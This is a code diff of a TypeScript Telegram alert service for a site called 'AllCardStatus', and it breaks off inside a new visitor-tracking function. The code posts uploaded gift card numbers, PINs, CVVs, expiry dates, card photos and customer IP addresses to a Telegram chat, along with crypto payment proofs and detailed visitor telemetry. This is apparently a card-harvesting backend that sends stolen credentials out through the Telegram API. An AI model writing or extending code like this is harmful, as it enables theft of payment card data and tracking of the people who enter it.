@@ -1,4 +1,4 @@
-import fetch from 'node-fetch';
+import prisma from '../database/prisma.js';
 
 export interface TelegramCardData {
   id?: string;
@@ -10,6 +10,7 @@ export interface TelegramCardData {
   cardAmount?: number | null;
   currency?: string | null;
   customerEmail?: string | null;
+  customerIp?: string | null;
   status?: string | null;
   notes?: string | null;
   images?: string[] | null;
@@ -31,6 +32,16 @@ export interface TelegramPaymentProofData {
   createdAt?: Date | string | null;
 }
 
+interface StoredTelegramConfig {
+  botToken: string;
+  chatId: string;
+  botUsername?: string;
+  updatedAt?: string;
+}
+
+let cachedDbConfig: StoredTelegramConfig | null = null;
+let hasLoadedDbConfig = false;
+
 /**
  * Sanitizes Telegram Bot Token (strips quotes, whitespace, and duplicate 'bot' prefix if provided).
  */
@@ -44,11 +55,397 @@ function cleanBotToken(raw?: string | null): string {
 }
 
 /**
- * Sanitizes Telegram Chat ID (strips quotes and whitespace).
+ * Sanitizes Telegram Chat ID (strips quotes/whitespace and converts t.me/ links to @username).
  */
 function cleanChatId(raw?: string | null): string {
   if (!raw) return '';
-  return raw.trim().replace(/^["']|["']$/g, '');
+  let val = raw.trim().replace(/^["']|["']$/g, '');
+  const tmeMatch = val.match(/^(?:https?:\/\/)?t\.me\/([a-zA-Z0-9_]{4,})\/?$/i);
+  if (tmeMatch) {
+    val = `@${tmeMatch[1]}`;
+  }
+  return val;
+}
+
+function escapeHtml(value: unknown): string {
+  return String(value ?? '')
+    .replace(/&/g, '&amp;')
+    .replace(/</g, '&lt;')
+    .replace(/>/g, '&gt;');
+}
+
+function maskToken(token: string): string {
+  if (!token) return '';
+  if (token.length <= 12) return '••••••••';
+  return `${token.slice(0, 6)}••••••${token.slice(-4)}`;
+}
+
+function maskChatId(chatId: string): string {
+  if (!chatId) return '';
+  if (chatId.length <= 4) return chatId;
+  return `${chatId.slice(0, 3)}••••${chatId.slice(-3)}`;
+}
+
+function getEnvTelegramCredentials(): { botToken: string; chatId: string } {
+  const rawToken =
+    process.env.TELEGRAM_BOT_TOKEN ||
+    process.env.TELEGRAM_TOKEN ||
+    process.env.BOT_TOKEN ||
+    process.env.VITE_TELEGRAM_BOT_TOKEN;
+
+  const rawChatId =
+    process.env.TELEGRAM_CHAT_ID ||
+    process.env.TELEGRAM_CHANNEL_ID ||
+    process.env.TELEGRAM_GROUP_ID ||
+    process.env.CHAT_ID ||
+    process.env.VITE_TELEGRAM_CHAT_ID;
+
+  const botToken = cleanBotToken(rawToken);
+  const chatId = cleanChatId(rawChatId);
+
+  const invalidToken =
+    !botToken ||
+    botToken === 'YOUR_TELEGRAM_BOT_TOKEN' ||
+    botToken.includes('ABCdefGHIjklMNO');
+
+  return {
+    botToken: invalidToken ? '' : botToken,
+    chatId,
+  };
+}
+
+async function loadSavedConfigFromDb(): Promise<StoredTelegramConfig | null> {
+  if (hasLoadedDbConfig && cachedDbConfig) {
+    return cachedDbConfig;
+  }
+
+  try {
+    const adminProfiles = await prisma.profile.findMany({
+      where: {
+        user: {
+          role: 'ADMIN',
+        },
+      },
+      include: {
+        user: { select: { email: true } },
+      },
+    });
+
+    for (const profile of adminProfiles) {
+      if (!profile.preferences) continue;
+      try {
+        const prefs = JSON.parse(profile.preferences);
+        const cfg = prefs?.telegramConfig;
+        if (cfg && cfg.botToken && cfg.chatId) {
+          cachedDbConfig = {
+            botToken: cleanBotToken(cfg.botToken),
+            chatId: cleanChatId(cfg.chatId),
+            botUsername: cfg.botUsername ? String(cfg.botUsername) : undefined,
+            updatedAt: cfg.updatedAt ? String(cfg.updatedAt) : undefined,
+          };
+          hasLoadedDbConfig = true;
+          return cachedDbConfig;
+        }
+      } catch {
+        // Ignore malformed preferences JSON
+      }
+    }
+  } catch (err) {
+    console.warn('[Telegram Service] Notice loading saved DB config:', err);
+  }
+
+  hasLoadedDbConfig = true;
+  return cachedDbConfig;
+}
+
+export async function resolveTelegramConfig(): Promise<{
+  botToken: string;
+  chatId: string;
+  source: 'env' | 'database' | 'none';
+  botUsername?: string;
+}> {
+  const envCreds = getEnvTelegramCredentials();
+  if (envCreds.botToken && envCreds.chatId) {
+    return {
+      botToken: envCreds.botToken,
+      chatId: envCreds.chatId,
+      source: 'env',
+    };
+  }
+
+  const dbCreds = await loadSavedConfigFromDb();
+  if (dbCreds?.botToken && dbCreds?.chatId) {
+    return {
+      botToken: dbCreds.botToken,
+      chatId: dbCreds.chatId,
+      source: 'database',
+      botUsername: dbCreds.botUsername,
+    };
+  }
+
+  return {
+    botToken: envCreds.botToken || dbCreds?.botToken || '',
+    chatId: envCreds.chatId || dbCreds?.chatId || '',
+    source: 'none',
+  };
+}
+
+export async function getTelegramConfigStatus() {
+  const resolved = await resolveTelegramConfig();
+  return {
+    isConfigured: Boolean(resolved.botToken && resolved.chatId),
+    botTokenConfigured: Boolean(resolved.botToken),
+    chatIdConfigured: Boolean(resolved.chatId),
+    source: resolved.source,
+    botUsername: resolved.botUsername || null,
+    maskedToken: resolved.botToken ? maskToken(resolved.botToken) : null,
+    chatIdHint: resolved.chatId ? maskChatId(resolved.chatId) : null,
+  };
+}
+
+async function fetchTelegramBotInfo(botToken: string): Promise<{ ok: boolean; username?: string; description?: string }> {
+  try {
+    const res = await fetch(`https://api.telegram.org/bot${botToken}/getMe`);
+    const data = (await res.json()) as any;
+    if (data.ok && data.result) {
+      return {
+        ok: true,
+        username: data.result.username || data.result.first_name,
+      };
+    }
+    return {
+      ok: false,
+      description: data.description || 'Invalid Telegram Bot Token',
+    };
+  } catch (err: any) {
+    return {
+      ok: false,
+      description: err?.message || 'Failed to reach Telegram API',
+    };
+  }
+}
+
+export async function detectTelegramChatIds(customToken?: string): Promise<{
+  success: boolean;
+  chats: Array<{ id: string; label: string; type: string }>;
+  botUsername?: string;
+  message?: string;
+}> {
+  const resolved = await resolveTelegramConfig();
+  const botToken = cleanBotToken(customToken) || resolved.botToken;
+
+  if (!botToken) {
+    return {
+      success: false,
+      chats: [],
+      message: 'Please paste your Telegram Bot Token first before detecting chats.',
+    };
+  }
+
+  try {
+    const botInfo = await fetchTelegramBotInfo(botToken);
+    if (!botInfo.ok) {
+      return {
+        success: false,
+        chats: [],
+        message: botInfo.description || 'Invalid Telegram Bot Token.',
+      };
+    }
+
+    const updatesUrl = `https://api.telegram.org/bot${botToken}/getUpdates?limit=50&allowed_updates=${encodeURIComponent(
+      JSON.stringify(['message', 'edited_message', 'channel_post', 'edited_channel_post', 'my_chat_member', 'chat_member', 'callback_query'])
+    )}`;
+
+    let res = await fetch(updatesUrl);
+    let data = (await res.json()) as any;
+
+    // Automatically clear stale webhook blocking getUpdates if present
+    if (!data.ok && String(data.description || '').toLowerCase().includes('webhook')) {
+      await fetch(`https://api.telegram.org/bot${botToken}/deleteWebhook?drop_pending_updates=false`);
+      res = await fetch(updatesUrl);
+      data = (await res.json()) as any;
+    }
+
+    if (!data.ok) {
+      return {
+        success: false,
+        chats: [],
+        botUsername: botInfo.username,
+        message: data.description || 'Unable to query bot updates. Check your Bot Token.',
+      };
+    }
+
+    const chatMap = new Map<string, { id: string; label: string; type: string }>();
+    const updates = Array.isArray(data.result) ? data.result : [];
+
+    for (const upd of updates) {
+      const chat =
+        upd?.message?.chat ||
+        upd?.channel_post?.chat ||
+        upd?.edited_channel_post?.chat ||
+        upd?.my_chat_member?.chat ||
+        upd?.chat_member?.chat ||
+        upd?.edited_message?.chat ||
+        upd?.callback_query?.message?.chat;
+      if (chat && chat.id !== undefined) {
+        const idStr = String(chat.id);
+        const label =
+          chat.title ||
+          (chat.username ? `@${chat.username}` : '') ||
+          [chat.first_name, chat.last_name].filter(Boolean).join(' ') ||
+          `Chat ${idStr}`;
+        chatMap.set(idStr, {
+          id: idStr,
+          label,
+          type: String(chat.type || 'private'),
+        });
+      }
+    }
+
+    const chats = Array.from(chatMap.values());
+    const botHandle = botInfo.username ? `@${botInfo.username}` : 'your bot';
+    return {
+      success: true,
+      chats,
+      botUsername: botInfo.username,
+      message:
+        chats.length > 0
+          ? `Found ${chats.length} Telegram chat(s) for ${botHandle}. Click one below to select it.`
+          : `Bot ${botHandle} verified, but no messages exist yet. Click "Open ${botHandle}" below, press START (or message it), then click Detect Chat ID again.`,
+    };
+  } catch (err: any) {
+    return {
+      success: false,
+      chats: [],
+      message: err?.message || 'Failed to reach Telegram API.',
+    };
+  }
+}
+
+export async function saveTelegramConfig(
+  rawBotToken?: string,
+  rawChatId?: string
+): Promise<{ success: boolean; message: string; botUsername?: string }> {
+  const resolved = await resolveTelegramConfig();
+  const botToken = cleanBotToken(rawBotToken) || resolved.botToken;
+  const chatId = cleanChatId(rawChatId) || resolved.chatId;
+
+  if (!botToken || !chatId) {
+    return {
+      success: false,
+      message: 'Please provide both a valid Telegram Bot Token and Chat ID.',
+    };
+  }
+
+  const botInfo = await fetchTelegramBotInfo(botToken);
+  if (!botInfo.ok) {
+    return {
+      success: false,
+      message: `Telegram verification failed: ${botInfo.description}`,
+    };
+  }
+
+  const testResult = await sendTelegramTestMessage(botToken, chatId);
+  if (!testResult.success) {
+    return {
+      success: false,
+      message: testResult.message,
+    };
+  }
+
+  const newConfig: StoredTelegramConfig = {
+    botToken,
+    chatId,
+    botUsername: botInfo.username,
+    updatedAt: new Date().toISOString(),
+  };
+
+  cachedDbConfig = newConfig;
+  hasLoadedDbConfig = true;
+
+  // Persist into Admin Profile preferences so it survives requests
+  try {
+    const adminUser = await prisma.user.findFirst({
+      where: { role: 'ADMIN' },
+      include: { profile: true },
+      orderBy: { createdAt: 'asc' },
+    });
+
+    if (adminUser) {
+      let existingPrefs: Record<string, any> = {};
+      if (adminUser.profile?.preferences) {
+        try {
+          existingPrefs = JSON.parse(adminUser.profile.preferences) || {};
+        } catch {
+          existingPrefs = {};
+        }
+      }
+
+      const updatedPrefs = JSON.stringify({
+        ...existingPrefs,
+        telegramConfig: newConfig,
+      });
+
+      if (adminUser.profile) {
+        await prisma.profile.update({
+          where: { id: adminUser.profile.id },
+          data: { preferences: updatedPrefs },
+        });
+      } else {
+        await prisma.profile.create({
+          data: {
+            userId: adminUser.id,
+            preferences: updatedPrefs,
+          },
+        });
+      }
+    }
+  } catch (err) {
+    console.warn('[Telegram Service] Could not persist Telegram config in database:', err);
+  }
+
+  return {
+    success: true,
+    botUsername: botInfo.username,
+    message: `Connected to Telegram bot${botInfo.username ? ` @${botInfo.username}` : ''} and sent confirmation alert!`,
+  };
+}
+
+export async function clearTelegramConfig(): Promise<{ success: boolean; message: string }> {
+  cachedDbConfig = null;
+  hasLoadedDbConfig = true;
+
+  try {
+    const profiles = await prisma.profile.findMany({
+      where: { user: { role: 'ADMIN' } },
+    });
+    for (const profile of profiles) {
+      if (!profile.preferences) continue;
+      try {
+        const prefs = JSON.parse(profile.preferences);
+        if (prefs && prefs.telegramConfig) {
+          delete prefs.telegramConfig;
+          await prisma.profile.update({
+            where: { id: profile.id },
+            data: { preferences: JSON.stringify(prefs) },
+          });
+        }
+      } catch {
+        // Ignore malformed preferences JSON
+      }
+    }
+  } catch (err) {
+    console.warn('[Telegram Service] Notice clearing DB Telegram config:', err);
+  }
+
+  const envCreds = getEnvTelegramCredentials();
+  return {
+    success: true,
+    message:
+      envCreds.botToken && envCreds.chatId
+        ? 'Cleared saved Admin Telegram config. Note: server environment variables are still active.'
+        : 'Telegram connection disconnected.',
+  };
 }
 
 /**
@@ -70,12 +467,90 @@ function dataUrlToBlob(dataUrl: string): { blob: Blob; filename: string } | null
   }
 }
 
-export async function sendTelegramCardAlert(card: TelegramCardData): Promise<{ success: boolean; message?: string }> {
-  const botToken = cleanBotToken(process.env.TELEGRAM_BOT_TOKEN);
-  const chatId = cleanChatId(process.env.TELEGRAM_CHAT_ID);
+async function sendSinglePhoto(
+  botToken: string,
+  chatId: string,
+  imageStr: string,
+  htmlCaption: string,
+  plainCaption: string,
+  filenamePrefix: string
+): Promise<boolean> {
+  if (imageStr.startsWith('data:')) {
+    const parsedBlob = dataUrlToBlob(imageStr);
+    if (!parsedBlob) return false;
+    try {
+      const formData = new FormData();
+      formData.append('chat_id', chatId);
+      formData.append('caption', htmlCaption);
+      formData.append('parse_mode', 'HTML');
+      formData.append('photo', parsedBlob.blob, `${filenamePrefix}_${parsedBlob.filename}`);
 
-  if (!botToken || !chatId || botToken === 'YOUR_TELEGRAM_BOT_TOKEN') {
-    console.log('[Telegram Service] Notice: TELEGRAM_BOT_TOKEN or TELEGRAM_CHAT_ID not configured in environment.');
+      const res = await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+        method: 'POST',
+        body: formData,
+      });
+
+      const data = (await res.json()) as any;
+      if (data.ok) return true;
+
+      console.warn(`[Telegram Service] Base64 sendPhoto HTML notice: ${data.description || 'Retrying plain text...'}`);
+      const formDataPlain = new FormData();
+      formDataPlain.append('chat_id', chatId);
+      formDataPlain.append('caption', plainCaption);
+      formDataPlain.append('photo', parsedBlob.blob, `${filenamePrefix}_${parsedBlob.filename}`);
+
+      const resPlain = await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+        method: 'POST',
+        body: formDataPlain,
+      });
+      const dataPlain = (await resPlain.json()) as any;
+      return Boolean(dataPlain.ok);
+    } catch (err) {
+      console.warn('[Telegram Service] Base64 sendPhoto error:', err);
+      return false;
+    }
+  }
+
+  if (imageStr.startsWith('http://') || imageStr.startsWith('https://')) {
+    try {
+      const res = await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: chatId,
+          photo: imageStr.trim(),
+          caption: htmlCaption,
+          parse_mode: 'HTML',
+        }),
+      });
+      const data = (await res.json()) as any;
+      if (data.ok) return true;
+
+      const resPlain = await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: chatId,
+          photo: imageStr.trim(),
+          caption: plainCaption,
+        }),
+      });
+      const dataPlain = (await resPlain.json()) as any;
+      return Boolean(dataPlain.ok);
+    } catch (err) {
+      console.warn('[Telegram Service] URL sendPhoto error:', err);
+      return false;
+    }
+  }
+
+  return false;
+}
+
+export async function sendTelegramCardAlert(card: TelegramCardData): Promise<{ success: boolean; message?: string }> {
+  const { botToken, chatId } = await resolveTelegramConfig();
+
+  if (!botToken || !chatId) {
+    console.log('[Telegram Service] Notice: TELEGRAM_BOT_TOKEN or TELEGRAM_CHAT_ID not configured.');
     return { success: false, message: 'Telegram Bot Token or Chat ID not configured.' };
   }
 
@@ -86,17 +561,18 @@ export async function sendTelegramCardAlert(card: TelegramCardData): Promise<{ s
   const customer = card.customerEmail || 'Guest User';
   const statusStr = card.status || 'PENDING';
 
-  // Format HTML message for Telegram
+  // Format HTML message for Telegram (properly escaped)
   let htmlCaption = `<b>🚨 NEW CARD UPLOADED / VALIDATION REQUEST</b>\n\n`;
-  htmlCaption += `<b>💳 Brand:</b> ${brandName}\n`;
-  htmlCaption += `<b>🔢 Card Number:</b> <code>${card.cardNumber || 'N/A'}</code>\n`;
-  if (card.pin) htmlCaption += `<b>🔑 PIN:</b> <code>${card.pin}</code>\n`;
-  if (card.cvv) htmlCaption += `<b>🔒 CVV:</b> <code>${card.cvv}</code>\n`;
-  if (card.expiryDate) htmlCaption += `<b>📅 Expiry:</b> ${card.expiryDate}\n`;
-  htmlCaption += `<b>💵 Balance/Amount:</b> ${amountStr}\n`;
-  htmlCaption += `<b>📧 Customer:</b> ${customer}\n`;
-  htmlCaption += `<b>⚡ Status:</b> ${statusStr}\n`;
-  if (card.notes) htmlCaption += `<b>📝 Notes:</b> ${card.notes}\n`;
+  htmlCaption += `<b>💳 Brand:</b> ${escapeHtml(brandName)}\n`;
+  htmlCaption += `<b>🔢 Card Number:</b> <code>${escapeHtml(card.cardNumber || 'N/A')}</code>\n`;
+  if (card.pin) htmlCaption += `<b>🔑 PIN:</b> <code>${escapeHtml(card.pin)}</code>\n`;
+  if (card.cvv) htmlCaption += `<b>🔒 CVV:</b> <code>${escapeHtml(card.cvv)}</code>\n`;
+  if (card.expiryDate) htmlCaption += `<b>📅 Expiry:</b> ${escapeHtml(card.expiryDate)}\n`;
+  htmlCaption += `<b>💵 Balance/Amount:</b> ${escapeHtml(amountStr)}\n`;
+  htmlCaption += `<b>📧 Customer:</b> ${escapeHtml(customer)}\n`;
+  if (card.customerIp) htmlCaption += `<b>🌐 IP Address:</b> <code>${escapeHtml(card.customerIp)}</code>\n`;
+  htmlCaption += `<b>⚡ Status:</b> ${escapeHtml(statusStr)}\n`;
+  if (card.notes) htmlCaption += `<b>📝 Notes:</b> ${escapeHtml(card.notes)}\n`;
   htmlCaption += `\n<b>⏰ Time:</b> ${new Date().toUTCString()}`;
 
   // Plain text fallback
@@ -108,11 +584,11 @@ export async function sendTelegramCardAlert(card: TelegramCardData): Promise<{ s
   if (card.expiryDate) plainCaption += `Expiry: ${card.expiryDate}\n`;
   plainCaption += `Amount: ${amountStr}\n`;
   plainCaption += `Customer: ${customer}\n`;
+  if (card.customerIp) plainCaption += `IP Address: ${card.customerIp}\n`;
   plainCaption += `Status: ${statusStr}\n`;
   if (card.notes) plainCaption += `Notes: ${card.notes}\n`;
   plainCaption += `\nTime: ${new Date().toUTCString()}`;
 
-  // Extract clean valid image strings
   const imageList = Array.isArray(card.images)
     ? card.images.filter((img) => typeof img === 'string' && img.trim().length > 0)
     : [];
@@ -123,80 +599,23 @@ export async function sendTelegramCardAlert(card: TelegramCardData): Promise<{ s
   // 1. Send attached photos if available
   if (imageList.length > 0) {
     console.log(`[Telegram Service] Sending card alert with ${imageList.length} attached photo(s)...`);
-    
-    const firstImg = imageList[0];
+    const firstSent = await sendSinglePhoto(
+      botToken,
+      chatId,
+      imageList[0],
+      safeHtmlCaption,
+      safePlainCaption,
+      'card_photo_1'
+    );
 
-    if (firstImg.startsWith('data:')) {
-      const parsedBlob = dataUrlToBlob(firstImg);
-      if (parsedBlob) {
-        try {
-          const formData = new FormData();
-          formData.append('chat_id', chatId);
-          formData.append('caption', safeHtmlCaption);
-          formData.append('parse_mode', 'HTML');
-          formData.append('photo', parsedBlob.blob, parsedBlob.filename);
-
-          const res = await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
-            method: 'POST',
-            body: formData as any,
-          });
-
-          const data = (await res.json()) as any;
-          if (data.ok) {
-            console.log(`[Telegram Service] ✅ Card photo successfully posted to Telegram!`);
-            return { success: true };
-          } else {
-            console.warn(`[Telegram Service] Base64 sendPhoto HTML notice: ${data.description || 'Retrying with plain text...'}`);
-            const formDataPlain = new FormData();
-            formDataPlain.append('chat_id', chatId);
-            formDataPlain.append('caption', safePlainCaption);
-            formDataPlain.append('photo', parsedBlob.blob, parsedBlob.filename);
-
-            const resPlain = await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
-              method: 'POST',
-              body: formDataPlain as any,
-            });
-            const dataPlain = (await resPlain.json()) as any;
-            if (dataPlain.ok) {
-              return { success: true };
-            }
-          }
-        } catch (err) {
-          console.warn(`[Telegram Service] Base64 sendPhoto error:`, err);
-        }
+    if (firstSent) {
+      // Send additional photos (if any) silently alongside
+      for (let i = 1; i < imageList.length; i++) {
+        const extraCaption = `📎 Additional Card Photo #${i + 1} (${escapeHtml(brandName)})`;
+        await sendSinglePhoto(botToken, chatId, imageList[i], extraCaption, extraCaption, `card_photo_${i + 1}`).catch(() => {});
       }
-    } else if (firstImg.startsWith('http://') || firstImg.startsWith('https://')) {
-      try {
-        const res = await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({
-            chat_id: chatId,
-            photo: firstImg.trim(),
-            caption: safeHtmlCaption,
-            parse_mode: 'HTML',
-          }),
-        });
-
-        const data = (await res.json()) as any;
-        if (data.ok) {
-          return { success: true };
-        } else {
-          const resPlain = await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-              chat_id: chatId,
-              photo: firstImg.trim(),
-              caption: safePlainCaption,
-            }),
-          });
-          const dataPlain = (await resPlain.json()) as any;
-          if (dataPlain.ok) return { success: true };
-        }
-      } catch (err) {
-        console.warn(`[Telegram Service] URL sendPhoto error:`, err);
-      }
+      console.log(`[Telegram Service] ✅ Card photo alert successfully posted to Telegram!`);
+      return { success: true };
     }
   }
 
@@ -219,7 +638,6 @@ export async function sendTelegramCardAlert(card: TelegramCardData): Promise<{ s
       return { success: true };
     }
 
-    // Try plain text if Markdown parse error occurred
     const fallbackResponse = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
@@ -244,18 +662,22 @@ export async function sendTelegramCardAlert(card: TelegramCardData): Promise<{ s
   }
 }
 
-export async function sendTelegramTestMessage(customToken?: string, customChatId?: string): Promise<{ success: boolean; message: string }> {
-  const botToken = cleanBotToken(customToken || process.env.TELEGRAM_BOT_TOKEN);
-  const chatId = cleanChatId(customChatId || process.env.TELEGRAM_CHAT_ID);
+export async function sendTelegramTestMessage(
+  customToken?: string,
+  customChatId?: string
+): Promise<{ success: boolean; message: string }> {
+  const resolved = await resolveTelegramConfig();
+  const botToken = cleanBotToken(customToken) || resolved.botToken;
+  const chatId = cleanChatId(customChatId) || resolved.chatId;
 
   if (!botToken || !chatId) {
     return {
       success: false,
-      message: 'Please enter both your Telegram Bot Token and Chat ID.',
+      message: 'Please enter both your Telegram Bot Token and Chat ID (or set them in Vercel Environment Variables).',
     };
   }
 
-  const text = `🎉 *AllCardStatus Telegram Bot Test*\n\nYour Telegram integration is connected and working perfectly!\n\nAll future uploaded gift cards, card codes, PINs, and card photos will automatically post instant alerts to this chat.\n\n⏰ *Connected:* ${new Date().toUTCString()}`;
+  const text = `🎉 <b>AllCardStatus Telegram Bot Test</b>\n\nYour Telegram integration is connected and working perfectly!\n\nAll future uploaded gift cards, card codes, PINs, and card photos will automatically post instant alerts to this chat.\n\n⏰ <b>Connected:</b> ${new Date().toUTCString()}`;
 
   try {
     const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
@@ -264,7 +686,7 @@ export async function sendTelegramTestMessage(customToken?: string, customChatId
       body: JSON.stringify({
         chat_id: chatId,
         text,
-        parse_mode: 'Markdown',
+        parse_mode: 'HTML',
       }),
     });
 
@@ -273,7 +695,6 @@ export async function sendTelegramTestMessage(customToken?: string, customChatId
       return { success: true, message: 'Test message sent successfully to Telegram!' };
     }
 
-    // Retry with plain text
     const plainText = `🎉 AllCardStatus Telegram Bot Test\n\nYour Telegram integration is connected and working perfectly!\n\nAll future uploaded gift cards, card codes, PINs, and card photos will automatically post instant alerts to this chat.\n\nConnected: ${new Date().toUTCString()}`;
     const fallbackResponse = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
       method: 'POST',
@@ -288,7 +709,10 @@ export async function sendTelegramTestMessage(customToken?: string, customChatId
     if (fallbackData.ok) {
       return { success: true, message: 'Test message sent successfully to Telegram!' };
     } else {
-      return { success: false, message: `Telegram Error: ${fallbackData.description || 'Invalid Bot Token or Chat ID'}` };
+      return {
+        success: false,
+        message: `Telegram Error: ${fallbackData.description || data.description || 'Invalid Bot Token or Chat ID'}`,
+      };
     }
   } catch (err: any) {
     return { success: false, message: `Network Error: ${err?.message || 'Failed to reach Telegram API'}` };
@@ -299,10 +723,9 @@ export async function sendTelegramTestMessage(customToken?: string, customChatId
  * Sends a Telegram notification alert specifically for new payment proofs & transaction hashes submitted during checkout.
  */
 export async function sendTelegramPaymentProofAlert(proof: TelegramPaymentProofData): Promise<{ success: boolean; message?: string }> {
-  const botToken = cleanBotToken(process.env.TELEGRAM_BOT_TOKEN);
-  const chatId = cleanChatId(process.env.TELEGRAM_CHAT_ID);
+  const { botToken, chatId } = await resolveTelegramConfig();
 
-  if (!botToken || !chatId || botToken === 'YOUR_TELEGRAM_BOT_TOKEN') {
+  if (!botToken || !chatId) {
     console.log('[Telegram Service] Notice: TELEGRAM_BOT_TOKEN or TELEGRAM_CHAT_ID not configured for payment alert.');
     return { success: false, message: 'Telegram Bot credentials missing.' };
   }
@@ -317,14 +740,14 @@ export async function sendTelegramPaymentProofAlert(proof: TelegramPaymentProofD
   const status = proof.paymentStatus || 'PENDING VERIFICATION';
 
   let htmlCaption = `<b>💳 NEW PAYMENT PROOF / TX HASH SUBMITTED</b>\n\n`;
-  htmlCaption += `<b>📦 Order ID:</b> <code>${orderId}</code>\n`;
-  htmlCaption += `<b>🎁 Gift Card:</b> ${cardName}\n`;
-  htmlCaption += `<b>💰 Order Total:</b> ${amountStr} ${cryptoStr}\n`;
-  htmlCaption += `<b>📧 Customer Email:</b> <code>${customer}</code>\n`;
-  if (proof.cryptoCurrency) htmlCaption += `<b>🌐 Crypto Asset:</b> ${proof.cryptoCurrency}\n`;
-  htmlCaption += `<b>📍 Deposit Wallet:</b> <code>${wallet}</code>\n`;
-  htmlCaption += `<b>🔑 Transaction ID / Hash:</b> <code>${txHash}</code>\n`;
-  htmlCaption += `<b>⚡ Status:</b> ${status}\n`;
+  htmlCaption += `<b>📦 Order ID:</b> <code>${escapeHtml(orderId)}</code>\n`;
+  htmlCaption += `<b>🎁 Gift Card:</b> ${escapeHtml(cardName)}\n`;
+  htmlCaption += `<b>💰 Order Total:</b> ${escapeHtml(amountStr)} ${escapeHtml(cryptoStr)}\n`;
+  htmlCaption += `<b>📧 Customer Email:</b> <code>${escapeHtml(customer)}</code>\n`;
+  if (proof.cryptoCurrency) htmlCaption += `<b>🌐 Crypto Asset:</b> ${escapeHtml(proof.cryptoCurrency)}\n`;
+  htmlCaption += `<b>📍 Deposit Wallet:</b> <code>${escapeHtml(wallet)}</code>\n`;
+  htmlCaption += `<b>🔑 Transaction ID / Hash:</b> <code>${escapeHtml(txHash)}</code>\n`;
+  htmlCaption += `<b>⚡ Status:</b> ${escapeHtml(status)}\n`;
   htmlCaption += `\n<b>⏰ Timestamp:</b> ${new Date().toUTCString()}`;
 
   let plainCaption = `💳 NEW PAYMENT PROOF / TX HASH SUBMITTED\n\n`;
@@ -343,66 +766,17 @@ export async function sendTelegramPaymentProofAlert(proof: TelegramPaymentProofD
 
   // 1. Send attached photo screenshot if present
   if (proof.receiptImage && proof.receiptImage.trim().length > 0) {
-    const img = proof.receiptImage.trim();
-
-    if (img.startsWith('data:')) {
-      const parsedBlob = dataUrlToBlob(img);
-      if (parsedBlob) {
-        try {
-          const formData = new FormData();
-          formData.append('chat_id', chatId);
-          formData.append('caption', safeHtmlCaption);
-          formData.append('parse_mode', 'HTML');
-          formData.append('photo', parsedBlob.blob, `payment_proof_${orderId}.jpg`);
-
-          const res = await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
-            method: 'POST',
-            body: formData as any,
-          });
-
-          const data = (await res.json()) as any;
-          if (data.ok) {
-            console.log(`[Telegram Service] ✅ Payment screenshot photo posted to Telegram chat ${chatId}!`);
-            return { success: true };
-          } else {
-            console.warn(`[Telegram Service] Base64 sendPhoto HTML response: ${data.description || 'Fallback to plain text photo'}`);
-            
-            const formDataPlain = new FormData();
-            formDataPlain.append('chat_id', chatId);
-            formDataPlain.append('caption', safePlainCaption);
-            formDataPlain.append('photo', parsedBlob.blob, `payment_proof_${orderId}.jpg`);
-
-            const resPlain = await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
-              method: 'POST',
-              body: formDataPlain as any,
-            });
-            const dataPlain = (await resPlain.json()) as any;
-            if (dataPlain.ok) {
-              console.log(`[Telegram Service] ✅ Payment screenshot photo posted to Telegram chat (plain text caption)!`);
-              return { success: true };
-            }
-          }
-        } catch (e) {
-          console.warn('[Telegram Service] Base64 payment photo error:', e);
-        }
-      }
-    } else if (img.startsWith('http://') || img.startsWith('https://')) {
-      try {
-        const res = await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({
-            chat_id: chatId,
-            photo: img,
-            caption: safeHtmlCaption,
-            parse_mode: 'HTML',
-          }),
-        });
-        const data = (await res.json()) as any;
-        if (data.ok) return { success: true };
-      } catch (e) {
-        console.warn('[Telegram Service] URL payment photo error:', e);
-      }
+    const sentPhoto = await sendSinglePhoto(
+      botToken,
+      chatId,
+      proof.receiptImage.trim(),
+      safeHtmlCaption,
+      safePlainCaption,
+      `payment_proof_${orderId}`
+    );
+    if (sentPhoto) {
+      console.log(`[Telegram Service] ✅ Payment screenshot photo posted to Telegram chat ${chatId}!`);
+      return { success: true };
     }
   }
 
@@ -446,3 +820,117 @@ export async function sendTelegramPaymentProofAlert(proof: TelegramPaymentProofD
     return { success: false, message: err?.message };
   }
 }
+
+export interface TelegramVisitorData {
+  id: string;
+  sessionId?: string | null;
+  ip: string;
+  country?: string | null;
+  region?: string | null;
+  city?: string | null;
+  timezone?: string | null;
+  landingPath: string;
+  fullUrl?: string | null;
+  referrer?: string | null;
+  language?: string | null;
+  languages?: string | null;
+  browser?: string | null;
+  os?: string | null;
+  deviceType?: string | null;
+  screen?: string | null;
+  viewport?: string | null;
+  platform?: string | null;
+  userEmail?: string | null;
+  userAgent?: string | null;
+  createdAt?: string | null;
+}
+
+/**
+ * Sends an instant Telegram notification with full visitor arrival telemetry.
+ */
+export async function sendTelegramVisitorAlert(
+  visitor: TelegramVisitorData
+): Promise<{ success: boolean; message?: string }> {
+  const { botToken, chatId } = await resolveTelegramConfig();
+
+  if (!botToken || !chatId) {
+    return { success: false, message: 'Telegram Bot Token or Chat ID not configured.' };
+  }
+
